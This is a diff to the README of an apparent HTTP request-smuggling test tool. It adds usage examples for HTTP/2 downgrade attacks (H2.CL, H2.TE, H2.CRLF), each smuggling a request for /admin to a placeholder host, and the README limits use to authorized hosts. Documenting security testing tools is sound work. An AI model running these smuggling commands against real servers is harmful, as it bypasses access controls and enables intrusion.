@@ -66,6 +66,31 @@ in chunked mode. No single obfuscation works everywhere; try the `--te-obfs` var
 # or: ./rawhttp --smuggle te.te --target target-host:80 --te-obfs dupe
 ```
 
+## HTTP/2 downgrade smuggling
+
+HTTP/2 requests are binary frames, not line-based text, so there is no `.txt`
+payload to ship — the request is built on the fly by `--h2smuggle`. The desync
+targets an H2 front-end that downgrades to HTTP/1.1 for its back-end.
+
+```sh
+# H2.CL - advertise a content-length one short of the real DATA body
+./rawhttp --h2smuggle cl --target target-host:443 --path / \
+          --smuggled $'GET /admin HTTP/1.1\r\nX-Ignore: x' --timeout 5000 --timing
+
+# H2.TE - inject transfer-encoding: chunked (illegal in H2, forwarded by lax front-ends)
+./rawhttp --h2smuggle te --target target-host:443 --smuggled SMUGGLED
+
+# H2.CRLF - embed CR/LF in a header value to split the downgraded request
+./rawhttp --h2smuggle crlf --target target-host:443 \
+          --smuggled $'GET /admin HTTP/1.1\r\nHost: target-host'
+```
+
+A plain HTTP/2 GET (no smuggling) is handy as a round-trip sanity check:
+
+```sh
+./rawhttp --h2 --target example.com:443 --path /
+```
+
 ## Legal
 
 Only point these at hosts you own or are explicitly authorized to test. See the top-level
